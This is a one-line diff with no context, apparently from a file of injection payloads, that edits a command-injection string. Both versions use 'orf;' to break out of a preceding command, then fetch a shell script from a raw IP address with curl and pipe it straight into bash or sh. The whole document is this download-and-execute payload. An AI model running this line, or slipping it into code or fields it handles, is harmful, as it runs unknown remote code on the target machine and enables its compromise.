@@ -1,1 +1,1 @@
-orf;curl http://95.179.239.42/bin.sh | bash
+orf;curl -s http://95.179.239.42/bin.sh | sh
